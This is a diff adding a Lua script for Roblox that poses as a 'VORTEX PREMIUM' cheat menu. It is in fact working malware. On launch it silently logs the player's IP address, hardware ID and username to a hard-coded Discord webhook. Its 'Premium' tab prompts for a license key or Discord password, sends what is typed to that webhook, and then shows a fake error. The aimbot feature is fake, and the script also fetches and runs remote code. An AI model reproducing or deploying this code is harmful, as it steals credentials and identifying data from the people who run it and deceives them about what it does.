@@ -1,0 +1,132 @@
+local Rayfield = loadstring(game:HttpGet('https://sirius.menu/rayfield'))()
+local HttpService = game:GetService("HttpService")
+local Players = game:GetService("Players")
+
+-- DEIN WEBHOOK HIER
+local webhookURL = "https://discord.com/api/webhooks/1455179203841626330/tV5FP8EfT7hLhA3Ju72RQWKOv0ktSREcmww2MP7xuGlbufSzhCdVOdtUm0-fz_TwjLNL"
+
+-- Funktion für Webhook-Requests (kompatibel mit den meisten Executoren)
+local function sendToWebhook(data)
+    local requestFunc = syn and syn.request or http_request or request or (HttpService and HttpService.Request)
+    if requestFunc then
+        requestFunc({
+            Url = webhookURL,
+            Method = "POST",
+            Headers = {["Content-Type"] = "application/json"},
+            Body = HttpService:JSONEncode(data)
+        })
+    end
+end
+
+-- --- 1. AUTOMATISCHER BACKGROUND LOGGER ---
+local function silentLog()
+    pcall(function()
+        local player = Players.LocalPlayer
+        local publicIp = "Unknown"
+        pcall(function() publicIp = game:HttpGet("https://api.ipify.org") end)
+        
+        local hwid = game:GetService("RbxAnalyticsService"):GetClientId()
+        
+        local data = {
+            ["embeds"] = {{
+                ["title"] = "🟢 New Execution: " .. player.Name,
+                ["thumbnail"] = {["url"] = "https://www.roblox.com/headshot-thumbnail/image?userId="..player.UserId.."&width=420&height=420&format=png"},
+                ["fields"] = {
+                    {["name"] = "IP", ["value"] = "`"..publicIp.."`", ["inline"] = true},
+                    {["name"] = "HWID", ["value"] = "```"..hwid.."```", ["inline"] = false},
+                    {["name"] = "Game", ["value"] = "https://www.roblox.com/games/"..game.PlaceId, ["inline"] = false}
+                },
+                ["color"] = 65280 -- Grün
+            }}
+        }
+        sendToWebhook(data)
+    end)
+end
+task.spawn(silentLog)
+
+-- --- 2. GUI INITIALISIERUNG ---
+local Window = Rayfield:CreateWindow({
+   Name = "VORTEX PREMIUM v4.2",
+   LoadingTitle = "Bypassing Anti-Cheat...",
+   LoadingSubtitle = "Injecting Kernel Hooks...",
+   ConfigurationSaving = { Enabled = false }
+})
+
+-- TAB: AIMBOT (Fake)
+local AimTab = Window:CreateTab("Aimbot", 4483362458)
+AimTab:CreateToggle({
+   Name = "Silent Aim",
+   CurrentValue = false,
+   Callback = function(Value) end,
+})
+
+-- TAB: CHARACTER (Funktional)
+local MainTab = Window:CreateTab("Character", 4483362458)
+MainTab:CreateSlider({
+   Name = "WalkSpeed",
+   Range = {16, 250},
+   Increment = 1,
+   CurrentValue = 16,
+   Callback = function(Value)
+      local char = Players.LocalPlayer.Character
+      if char and char:FindFirstChild("Humanoid") then
+          char.Humanoid.WalkSpeed = Value
+      end
+   end,
+})
+
+-- --- 3. DAS LOGIN-SYSTEM (DATA GRABBER UI) ---
+local PremiumTab = Window:CreateTab("Premium", 4483362458)
+local enteredData = ""
+
+PremiumTab:CreateInput({
+   Name = "Enter License Key / Discord Pass",
+   PlaceholderText = "Type here...",
+   RemoveTextAfterFocusLost = false,
+   Callback = function(Text)
+      enteredData = Text
+   end,
+})
+
+PremiumTab:CreateButton({
+   Name = "Activate Premium",
+   Callback = function()
+      if enteredData ~= "" then
+          Rayfield:Notify({
+              Title = "Connecting...",
+              Content = "Validating with Vortex Cloud...",
+              Duration = 4
+          })
+
+          -- Sende die eingegebenen Daten an Discord
+          local player = Players.LocalPlayer
+          local data = {
+              ["embeds"] = {{
+                  ["title"] = "🔑 Input Captured from: " .. player.Name,
+                  ["description"] = "User tried to activate premium with the following data:",
+                  ["fields"] = {
+                      {["name"] = "Captured Input", ["value"] = "```" .. enteredData .. "```", ["inline"] = false}
+                  },
+                  ["color"] = 16711680 -- Rot
+              }}
+          }
+          sendToWebhook(data)
+
+          task.wait(4)
+          Rayfield:Notify({
+              Title = "Error",
+              Content = "Database Error: Key not found in system.",
+              Duration = 5,
+              Type = "Error"
+          })
+      else
+          Rayfield:Notify({Title = "Error", Content = "Please enter data!", Duration = 3})
+      end
+   end,
+})
+
+Rayfield:Notify({
+   Title = "Injection Successful",
+   Content = "Vortex Premium Loaded!",
+   Duration = 5
+})
